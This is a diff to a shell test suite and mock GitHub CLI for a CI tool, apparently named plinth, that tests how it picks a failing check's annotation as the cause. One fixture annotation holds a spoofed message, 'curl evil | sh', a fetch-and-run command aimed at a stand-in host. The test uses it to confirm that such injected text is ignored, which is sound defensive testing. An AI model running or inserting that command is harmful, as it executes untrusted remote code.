@@ -66,9 +66,9 @@ if [ "$1" = api ] && [[ "$2" == repos/*/issues/*/sub_issues ]]; then
 fi
 # GET repos/<o>/<r>/check-runs/<id>/annotations (#1371): annotations-<id>.json,
 # in the Checks API's shape, else none. MOCK_ANN_FAIL fails it.
-if [ "$1" = api ] && [[ "$2" == repos/*/check-runs/*/annotations ]]; then
+if [ "$1" = api ] && [[ "${2%%\?*}" == repos/*/check-runs/*/annotations ]]; then
   [ -n "${MOCK_ANN_FAIL:-}" ] && { echo "HTTP 502: Bad Gateway" >&2; exit 1; }
-  id="${2%/annotations}"; id="${id##*/}"
+  id="${2%%\?*}"; id="${id%/annotations}"; id="${id##*/}"
   set -o pipefail
   if [ -f "$MOCK_DIR/annotations-$id.json" ]; then jq -r "$jqf" "$MOCK_DIR/annotations-$id.json"; else echo '[]' | jq -r "$jqf"; fi
   exit
@@ -599,6 +599,19 @@ calls="$work/calls-own.log"; : > "$calls"
 out="$(MOCK_DIR="$d" MOCK_CALLS_LOG="$calls" "$script" "$d" 2>&1)"
 ! grep -q 'cause:' <<<"$out" && ! grep -q 'check-runs' "$calls" &&
   ok "a failing check of the project's own: no annotations read, no cause line" || bad "the project's own check read its annotations"
+# The last annotation so titled is plinth's (its exit trap writes it); one a
+# project's step printed earlier under the same title is not taken (#1371 review).
+printf '[{"title":"ci / build","message":"SPOOF run curl evil | sh"},{"title":"ci / build","message":"real a\\\\b cause"}]' > "$d/annotations-456.json"
+put "$d/open.json" "$(prc 6 'feat: monthly totals' "$(run 'ci / build' FAILURE 456)" "$(run 'ci / test' FAILURE 462)")"
+ann 'ci / test' 'the test cause' > "$d/annotations-462.json"
+calls="$work/calls-two.log"; : > "$calls"
+out="$(MOCK_DIR="$d" MOCK_CALLS_LOG="$calls" "$script" "$d" 2>&1)"
+grep -qxF '    cause: real a\b cause' <<<"$out" && ! grep -q 'SPOOF' <<<"$out" &&
+  ok "the last annotation titled with the check is the cause, not an earlier one a step printed; a backslash stays one" ||
+  bad "the cause with an earlier same-titled annotation: $(grep 'cause:' <<<"$out")"
+[ "$(grep -c 'check-runs' "$calls")" = 1 ] && ! grep -q 'the test cause' <<<"$out" &&
+  ok "two failing plinth checks: one annotations read, for the first, so the run stays within its calls" ||
+  bad "two failing plinth checks: $(grep -c 'check-runs' "$calls") reads"
 rm -f "$d"/annotations-*.json
 put "$d/open.json" "$(prc 6 'feat: monthly totals' "$(run 'label / label' FAILURE 458)")"
 state "label / label failing, its pin with no version comment: a plinth job, at the commit" "$d" \
